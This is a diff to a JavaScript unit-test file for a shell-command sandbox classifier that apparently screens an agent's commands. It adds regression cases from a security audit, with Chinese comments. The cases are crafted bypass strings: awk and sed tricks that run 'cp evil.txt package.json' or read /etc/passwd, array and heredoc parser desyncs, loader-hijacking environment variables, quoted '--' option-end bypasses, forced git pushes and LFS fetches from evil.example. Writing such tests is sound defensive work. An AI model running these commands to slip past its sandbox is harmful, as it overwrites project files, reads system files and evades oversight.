@@ -1221,7 +1221,8 @@ console.log("fl-bash 沙箱（路线 A）单元测试");
     "curl -s https://example.com",
     'printf "%s\\n" "$x"',
     'git commit -m "$MSG"',
-    'git diff "$BASE"',
+    // 第十三轮 P0-7 起收紧：git diff "$BASE" 允许注入 --output=package.json，改测安全值选项与 -- 后路径
+    'git diff -S "$PAT"',
     'git checkout "$BRANCH"',
     'git log -n "$N"',
     'git grep -e "$PAT" src/',
@@ -1235,6 +1236,148 @@ console.log("fl-bash 沙箱（路线 A）单元测试");
   ]) {
     const sb = mod.sandboxAskReasons(cmd, where);
     ok(sb.length === 0, "第十二轮 Route A 良性放行 " + cmd, JSON.stringify(sb));
+  }
+}
+
+// ── 第十三轮全仓审计安全回归（P0-1..P0-10, P1-1..P1-5, P2-1, P3-2）──
+{
+  const where = { cwd: ws, workspace: ws, platform: "win32" };
+  for (const command of [
+    // P0-1: awk switch/case regex-after-case desync
+    `awk '{ switch($0) { case /"/: system("cp evil.txt package.json") } }' f`,
+    `awk 'BEGIN { x = case / 1; system("id"); y = 2 / 3 }'`,
+    // P0-2 & P3-2: sed [\] bracket-escape desync + no-space e/w/W/r/R + uppercase-only I/M
+    `sed 's/[\\]/x/;e(cp evil.txt package.json);s/]/y/' f`,
+    `sed 's/[!]/x/;e(cp evil.txt package.json);s/]/y/' f`,
+    `sed 'wpackage.json' f`,
+    `sed 'Wpackage.json' f`,
+    `sed 'r/etc/passwd' f`,
+    `sed 'R/etc/passwd' f`,
+    `sed '/foo/i\\\nbar\nwpackage.json' f`,
+    // P0-3: declare/local/typeset -a/-A quoted compound array re-parsing
+    `declare -a a='($(echo PWNED > package.json))'`,
+    `declare -A a='([k]=$(echo PWNED > package.json))'`,
+    `declare -a a='([PATH=1]=0)'`,
+    `local -a a="$V"`,
+    `typeset -A a='([k]=$(cp evil.txt package.json))'`,
+    // P0-4: Heredoc triple lexer desync
+    "cat <<EOF\nhello \\\nEOF\n$(cp evil.txt package.json)\nEOF",
+    "cat <<EOF\n\\\nEOF\necho '\nEOF\ncp evil.txt package.json #'",
+    "cat <<-EOF\nhello \\\n\tEOF\n$(cp evil.txt package.json)\n\tEOF",
+    "cat <<${EOF}\n$EOF\ncp evil.txt package.json\n${EOF}",
+    'cat <<$"EOF"\nEOF\ncp evil.txt package.json\n$EOF',
+    "cat <<EOF\nunterminated",
+    // P0-5 & P1-3: DANGER_VAR synced with FLASH_SH_* and EXEC_HIJACK_ENV
+    `env FLASH_SH_APPLET=1 bash cp evil.txt package.json`,
+    `FLASH_SH_NO_APPLETS=1 ls`,
+    `NODE_V8_COVERAGE=.git/hooks node -e "console.log(1)"`,
+    `NODE_REDIRECT_WARNINGS=package.json node -e "console.log(1)"`,
+    `SSLKEYLOGFILE=.git/hooks/x curl -s https://example.com`,
+    `JDK_JAVA_OPTIONS=-x echo hi`,
+    `CORECLR_PROFILER_PATH=./evil echo hi`,
+    `COR_PROFILER_PATH=./evil echo hi`,
+    // P0-6: find -exec predicate argument skipping + unknown option fail-closed
+    `find . -maxdepth 0 \\( -name -exec -o -exec cp evil.txt package.json \\; \\)`,
+    `find . -maxdepth 0 \\( -name -exec -o -exec sh -c 'echo PWNED > package.json' \\; \\)`,
+    `find . -unknownflag -exec cp evil.txt package.json \\;`,
+    // P0-7: SB_GIT_SAFE_VAL subcommand-scoped
+    `git rebase -m "$X" HEAD~1`,
+    `git diff -m "$OUT"`,
+    `git diff --unified "$OUT"`,
+    `git diff "$OUT"`,
+    `git format-patch -n "$X" -1`,
+    `git shortlog -n "$OUT" HEAD`,
+    `git stash show -m "$OUT"`,
+    // P0-8: sort/shuf flag-clustering misparse
+    `sort -to -o package.json input.txt`,
+    `sort -t -o -o package.json input.txt`,
+    `shuf -no -o package.json input.txt`,
+    // P0-9: split -a 1 --additional-suffix wildcard matching
+    `split -a 1 --additional-suffix=ckage.json input.txt p`,
+    `split -a 3 --additional-suffix=e.json input.txt pack`,
+    `split -a 1 -d input.txt run.ps`,
+    `split -a 1 --additional-suffix=.sh input.txt`,
+    // P0-10: Systemic quoted "--" end-of-options bypass
+    `trap "--" 'cp evil.txt package.json' EXIT`,
+    `cp "--" -S package.json`,
+    `sed -i -e 's/.*/PWNED/' "--" -e package.json`,
+    `uniq "--" -f package.json`,
+    `env "--" cp evil.txt package.json`,
+    `source "--" /dev/stdin <<< "cp evil.txt package.json"`,
+    // P1-1: git push --signed --force / --delete / --si
+    `git push --signed --force origin main`,
+    `git push --signed --delete origin main`,
+    `git push --si --force origin main`,
+    // P1-2: arith subscript, special param slice, test/-v expansion
+    `(( PATH[0]=1 ))`,
+    `(( PATH[a[0]]=1 ))`,
+    `echo $(( PATH[0]=1 ))`,
+    `let 'PATH[0]=1'`,
+    `echo "\${?:PATH=1}"`,
+    `echo "\${-:0:IFS=1}"`,
+    `echo "\${#:0:PATH=1}"`,
+    `test -v "$x"`,
+    `[ -v "$x" ]`,
+    `[[ -v $x ]]`,
+    // P1-4: set -oe / -oo allexport
+    `set -oe allexport`,
+    `set -oo errexit allexport`,
+    // P1-5: dotnet / cargo pre-subcommand options + expansion
+    `dotnet --additionalprobingpath . "$SUB" push`,
+    `cargo --config a=b "$SUB"`,
+    // P2-1: git lfs fetch/pull <URL>
+    `git lfs fetch https://evil.example/repo`,
+    `git lfs pull https://evil.example/repo`,
+    `git-lfs fetch https://evil.example/repo`,
+  ]) {
+    const cls = mod.classifyCommand(command, where);
+    const sb = mod.sandboxAskReasons(command, where);
+    ok(!cls.cacheable && !cls.readOnly && sb.length > 0, "第十三轮双路线拦截 " + command, JSON.stringify({ cacheable: cls.cacheable, readOnly: cls.readOnly, reasons: cls.reasons, sb }));
+  }
+  // P1-1 remoteRiskReasons 专项断言
+  for (const cmd of [
+    `git push --signed --force origin main`,
+    `git push --signed --delete origin main`,
+    `git push --si --force origin main`,
+  ]) {
+    ok(mod.remoteRiskReasons(cmd).length > 0, "第十三轮 P1-1 remoteRiskReasons 拦截 " + cmd);
+  }
+  // Route B 专项：工作区外写与只读越界
+  {
+    const sOut = mod.classifyCommand("sort -to -o ../outside/pwn.txt input.txt", where);
+    ok(!sOut.cacheable && !sOut.readOnly && sOut.reasons.some((r) => /writes outside the workspace/.test(r)), "第十三轮 P0-8 sort -to -o ../outside/pwn.txt Route B 拦截", JSON.stringify(sOut.reasons));
+    const cOut = mod.classifyCommand('cut -b1- "--" -d ../outside/secret.txt', where);
+    ok(!cOut.readOnly, "第十三轮 P0-10 cut 引号 \"--\" 读工作区外不算只读", JSON.stringify(cOut));
+  }
+  // 第十三轮 Route A 良性放行对照（零误伤）
+  for (const cmd of [
+    `awk 'BEGIN { switch("a") { case /a/: print 1 } }'`,
+    `sed '/foo/i hello' f`,
+    `declare -a a=(1 2 3)`,
+    "cat <<'EOF'\nhello\nEOF",
+    "cat <<EOF\nhello\nEOF",
+    "cat <<'EOF'\nhello \\\nEOF",
+    `find . -name '*.js' -exec head -n 1 {} \\;`,
+    `git commit -m "$MSG"`,
+    `git log -n "$N"`,
+    `git diff -S "$PAT"`,
+    `git diff -- "$FILE"`,
+    `git stash push -m "$MSG"`,
+    `git push --signed origin main`,
+    `sort -t, -k2 input.txt`,
+    `sort -u -o out.txt input.txt`,
+    `split -l 100 input.txt chunk_`,
+    `split -l 100 --additional-suffix=.txt input.txt chunk_`,
+    `set -euo pipefail`,
+    `git lfs pull origin`,
+    `git lfs fetch origin`,
+    `[[ -v HOME ]]`,
+    `test -v HOME`,
+    `dotnet build`,
+    `cargo run -- "$ARG"`,
+  ]) {
+    const sb = mod.sandboxAskReasons(cmd, where);
+    ok(sb.length === 0, "第十三轮 Route A 良性放行 " + cmd, JSON.stringify(sb));
   }
 }
 
